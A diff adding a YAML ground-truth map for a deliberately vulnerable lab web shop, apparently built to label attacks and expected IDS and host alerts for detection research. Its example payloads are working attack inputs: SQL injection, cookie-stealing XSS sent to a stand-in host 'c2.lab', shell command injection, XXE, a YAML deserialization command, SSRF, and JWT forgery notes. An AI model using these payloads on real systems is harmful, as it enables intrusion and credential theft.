@@ -1,0 +1,290 @@
+# GAKY ground-truth map — the labeling oracle for your correlation pipeline.
+#
+# Each `gaky_endpoint_id` here matches the value the app writes into the JSON
+# access log (logs/gaky_access.log, field `gaky_endpoint_id`). Join on that
+# field to label any request as benign vs. a specific attack class, and to know
+# which sensor(s) should have fired. `attack_stage` uses MITRE ATT&CK tactic
+# names so you can reconstruct kill chains for the GNN/LTN correlation graph.
+
+meta:
+  app: GAKY Furnishings
+  version: "1.4"
+  log_file: logs/gaky_access.log
+  join_key: gaky_endpoint_id
+
+endpoints:
+
+  - id: storefront.search
+    route: "/search?q="
+    method: GET
+    vuln_class: sqli
+    owasp: "A03 Injection"
+    attack_stage: ["Discovery", "Collection", "Credential Access"]
+    example_payload: "' UNION SELECT id,username,password_md5,role,email,api_token FROM users-- -"
+    expected_suricata: "ET WEB_SPECIFIC SQL injection (UNION/OR patterns in URI)"
+    expected_wazuh: "web access-log rule; 500 spike; DB error strings"
+    host_signal: "MySQL general/query log shows UNION against users"
+    notes: "Also reflected XSS on the same param (q echoed unescaped)."
+
+  - id: auth.login
+    route: "/login"
+    method: POST
+    vuln_class: sqli
+    owasp: "A03 Injection / A07 Auth Failures"
+    attack_stage: ["Initial Access", "Credential Access"]
+    example_payload: "username=admin'-- -&password=x"
+    expected_suricata: "SQLi POST body sig; auth bypass patterns"
+    expected_wazuh: "successful login without matching password hash; auth anomaly"
+    host_signal: "app log: session established for admin from attacker IP"
+    notes: "No lockout -> also brute-forceable (many POST /login = Wazuh 5710-style)."
+
+  - id: storefront.add_review
+    route: "/product/<id>/review"
+    method: POST
+    vuln_class: xss_stored
+    owasp: "A03 Injection (XSS)"
+    attack_stage: ["Persistence", "Collection"]
+    example_payload: "body=<script>fetch('http://c2.lab/'+document.cookie)</script>"
+    expected_suricata: "script tag in POST body (weaker signal)"
+    expected_wazuh: "stored payload persists; later served on /product/<id>"
+    host_signal: "review row in DB contains <script>"
+    notes: "Fires when any user later views the product page."
+
+  - id: tickets.new
+    route: "/tickets/new"
+    method: POST
+    vuln_class: xss_stored
+    owasp: "A03 Injection (XSS)"
+    attack_stage: ["Persistence"]
+    example_payload: "subject=<img src=x onerror=alert(1)>"
+    expected_suricata: "event tag in multipart body"
+    expected_wazuh: "payload stored; served to agent on ticket view (agent-targeted)"
+    host_signal: "ticket/message row contains HTML payload"
+    notes: "Good agent-targeting scenario (customer -> agent XSS)."
+
+  - id: files.serve_upload
+    route: "/uploads/<name>"
+    method: GET
+    vuln_class: xss_stored
+    owasp: "A05 Misconfiguration"
+    attack_stage: ["Execution", "Persistence"]
+    example_payload: "upload notice.html containing <script>… then open /uploads/notice.html"
+    expected_suricata: "html/svg served from uploads path"
+    host_signal: "attacker-controlled file in uploads/ served as text/html"
+
+  - id: storefront.cart_add
+    route: "/cart/add"
+    method: POST
+    vuln_class: business_logic
+    owasp: "A04 Insecure Design"
+    attack_stage: ["Impact"]
+    example_payload: "qty=-5   (negative quantity)"
+    expected_suricata: "none (semantic)"
+    expected_wazuh: "app log: negative qty / anomalous order total"
+    host_signal: "order_items with negative qty or client-overridden unit_price"
+    notes: "checkout also trusts price_<pid> override."
+
+  - id: storefront.order_view
+    route: "/order/<id>"
+    method: GET
+    vuln_class: idor
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Discovery", "Collection"]
+    example_payload: "walk /order/1, /order/2, /order/3 …"
+    expected_suricata: "none (looks legitimate)"
+    expected_wazuh: "one session enumerating sequential object IDs"
+    host_signal: "access log: single session_id/src_ip hitting many /order/<n>"
+    notes: "Deliberately quiet on network -> host-log correlation test case."
+
+  - id: tickets.view
+    route: "/ticket/<id>"
+    method: GET
+    vuln_class: idor
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Discovery", "Collection"]
+    example_payload: "walk /ticket/1..N as a low-priv user"
+    expected_wazuh: "sequential ticket-id access by non-owner session"
+    host_signal: "access log ID-walk pattern"
+
+  - id: files.download
+    route: "/download?file="
+    method: GET
+    vuln_class: path_traversal
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Collection", "Credential Access"]
+    example_payload: "file=../../../../etc/passwd"
+    expected_suricata: "ET WEB_SERVER directory traversal (../, %2e%2e)"
+    expected_wazuh: "web rule for traversal; access to files outside webroot"
+    host_signal: "app reads /etc/passwd or data/.internal_notes.txt"
+    notes: "Chains with upload: read back a dropped payload."
+
+  - id: admin.dashboard
+    route: "/admin/"
+    method: GET
+    vuln_class: broken_access_control
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Privilege Escalation"]
+    example_payload: "any authenticated non-admin requests /admin/*"
+    expected_wazuh: "non-admin principal accessing /admin path"
+    host_signal: "access log: role=customer user on /admin/*"
+    notes: "Missing function-level authorization."
+
+  - id: admin.users
+    route: "/admin/users"
+    method: GET
+    vuln_class: sensitive_exposure
+    owasp: "A02 Cryptographic Failures / A01"
+    attack_stage: ["Credential Access", "Collection"]
+    example_payload: "GET /admin/users -> password_md5 + api_token dump"
+    host_signal: "response body contains 32-char md5 hashes for all users"
+
+  - id: admin.set_role
+    route: "/admin/users/role"
+    method: POST
+    vuln_class: privilege_escalation
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Privilege Escalation"]
+    example_payload: "uid=<self>&role=admin"
+    expected_wazuh: "role change event; self-elevation"
+    host_signal: "users.role updated to admin"
+
+  - id: admin.ping
+    route: "/admin/ping"
+    method: POST
+    vuln_class: command_injection
+    owasp: "A03 Injection"
+    attack_stage: ["Execution", "Discovery"]
+    example_payload: "host=127.0.0.1; id; cat /etc/passwd"
+    expected_suricata: "shell metacharacters in POST body"
+    expected_wazuh: "NEW PROCESS off web user (sh -c, id, cat) — strongest anchor"
+    host_signal: "process telemetry: gaky-web spawns /bin/sh child"
+    notes: "Two-source correlation gold: network payload + host process alert."
+
+  - id: admin.supplier_feed
+    route: "/admin/supplier-feed"
+    method: POST
+    vuln_class: ssrf
+    owasp: "A10 SSRF"
+    attack_stage: ["Discovery", "Lateral Movement (precursor)"]
+    example_payload: "url=http://169.254.169.254/latest/meta-data/  or  http://10.10.10.5/"
+    expected_suricata: "egress from web host to internal VLAN / metadata IP"
+    expected_wazuh: "outbound connection from a host that should not initiate it"
+    host_signal: "netflow: gaky-web -> internal address"
+    notes: "Best network-side lateral-movement precursor in the app."
+
+  - id: admin.quote_preview
+    route: "/admin/quote-preview"
+    method: POST
+    vuln_class: ssti
+    owasp: "A03 Injection"
+    attack_stage: ["Execution"]
+    example_payload: "template={{7*7}} then {{config}} then RCE gadget"
+    expected_suricata: "{{ }} template payloads in POST body"
+    expected_wazuh: "RCE -> process spawn if gadget used"
+    host_signal: "Jinja SSTI can reach os via subclass gadget -> process telemetry"
+
+  - id: admin.import_config
+    route: "/admin/import"
+    method: POST
+    vuln_class: insecure_deserialization
+    owasp: "A08 Data Integrity Failures"
+    attack_stage: ["Execution"]
+    example_payload: '!!python/object/apply:os.system ["id"]'
+    expected_suricata: "yaml python/object tags in body"
+    expected_wazuh: "process spawn off web user"
+    host_signal: "python -> /bin/sh via yaml UnsafeLoader"
+
+  - id: api.get_user
+    route: "/api/v1/user/<id>"
+    method: GET
+    vuln_class: bola
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Collection", "Credential Access"]
+    example_payload: "Bearer <any-valid-jwt>; iterate id=1..N"
+    expected_wazuh: "single token reading many user objects"
+    host_signal: "API access log: token X reads users 1..N incl. hashes"
+    notes: "JWT also accepts alg:none -> forge a token without the secret."
+
+  - id: api.update_user
+    route: "/api/v1/user/<id>"
+    method: PUT
+    vuln_class: mass_assignment
+    owasp: "A01 / A08"
+    attack_stage: ["Privilege Escalation"]
+    example_payload: '{"role":"admin"}'
+    host_signal: "users.role changed via API by non-admin token"
+
+  - id: b2b.order
+    route: "/b2b/order"
+    method: POST
+    vuln_class: xxe
+    owasp: "A05 Misconfiguration"
+    attack_stage: ["Collection", "Credential Access"]
+    example_payload: '<!DOCTYPE o [<!ENTITY x SYSTEM "file:///etc/passwd">]><order><customer>&x;</customer></order>'
+    expected_suricata: "XML with <!ENTITY / SYSTEM in body"
+    expected_wazuh: "app reads local file / makes outbound fetch"
+    host_signal: "file read or SSRF via entity resolution"
+
+  # ---- misconfig / info-disclosure surfaces (recon anchors) ----
+  - id: index                      # served by top-level routes
+    route: "/debug /backup.sql /.git/config /robots.txt"
+    method: GET
+    vuln_class: security_misconfig
+    owasp: "A05 Misconfiguration"
+    attack_stage: ["Reconnaissance", "Discovery"]
+    example_payload: "GET /debug (leaks JWT secret + DB creds); GET /backup.sql"
+    expected_suricata: "scanner UA (Nikto/dirb); 404 storm then hits on sensitive paths"
+    expected_wazuh: "access to /debug, /.git, /backup.sql"
+    host_signal: "recon burst preceding exploitation"
+
+# ---- Deliberately vulnerable components (document CVEs for A06) ----
+# See requirements.txt: pinned older Werkzeug/PyYAML/lxml illustrate
+# "Vulnerable and Outdated Components". Adjust to hit CVE-specific Suricata sigs.
+
+  - id: vpn.portal_login
+    route: "/vpn/login"
+    method: POST
+    vuln_class: sqli
+    owasp: "A03 Injection / A07 Auth Failures"
+    attack_stage: ["Initial Access", "Credential Access"]
+    example_payload: "username=dkim'-- -&password=x   (or spray: valid user + weak password)"
+    expected_suricata: "SQLi POST body sig; repeated POST /vpn/login from one src = spray/brute"
+    expected_wazuh: "burst of POST /vpn/login; auth success without matching stored password"
+    host_signal: "gaky_access.log vpn.portal_login; same cred later authenticates to OpenVPN (10.12.20.12)"
+    notes: "No lockout -> password spraying / credential stuffing. VPN pw == AD pw."
+
+  - id: vpn.config_download
+    route: "/vpn/config"
+    method: GET
+    vuln_class: sensitive_data_exposure
+    owasp: "A02 Cryptographic Failures / A07"
+    attack_stage: ["Credential Access", "Collection"]
+    example_payload: "GET /vpn/config   (authenticated; downloads gaky-<user>.ovpn over cleartext HTTP)"
+    expected_suricata: "OpenVPN client profile ('client'/'remote'/'BEGIN OpenVPN Static key') in HTTP response body"
+    expected_wazuh: ".ovpn served 200; config file download event"
+    host_signal: "gaky_access.log vpn.config_download; CA cert + tls-auth key leave over HTTP"
+    notes: "Plaintext transport -> sniffable (T1040). Config + one cracked password = full remote access."
+
+  - id: vpn.config_idor
+    route: "/vpn/config?user="
+    method: GET
+    vuln_class: idor
+    owasp: "A01 Broken Access Control"
+    attack_stage: ["Discovery", "Collection", "Credential Access"]
+    example_payload: "GET /vpn/config?user=dkim   (logged in as any user; iterate to harvest all 25)"
+    expected_suricata: "many GET /vpn/config?user= with varying user param from one src"
+    expected_wazuh: "single session enumerating multiple usernames; 404 vs 200 = account enumeration"
+    host_signal: "gaky_access.log vpn.config_idor, distinct 'user' values under one session_id"
+    notes: "No ownership check on ?user=. 404 for unknown = user enumeration -> feeds spray / Kerberoast target list."
+
+  - id: vpn.config_open
+    route: "/vpn/gaky.ovpn"
+    method: GET
+    vuln_class: broken_access_control
+    owasp: "A01 Broken Access Control / A05 (forced browsing)"
+    attack_stage: ["Initial Access", "Collection"]
+    example_payload: "GET /vpn/gaky.ovpn   (NO authentication)"
+    expected_suricata: "unauthenticated .ovpn download; CA cert + tls-auth key in response body"
+    expected_wazuh: "200 on /vpn/gaky.ovpn with no prior auth/session"
+    host_signal: "gaky_access.log vpn.config_open with user=null"
+    notes: "Shared profile (CA + ta.key) obtainable with zero creds; attacker then only needs any password."
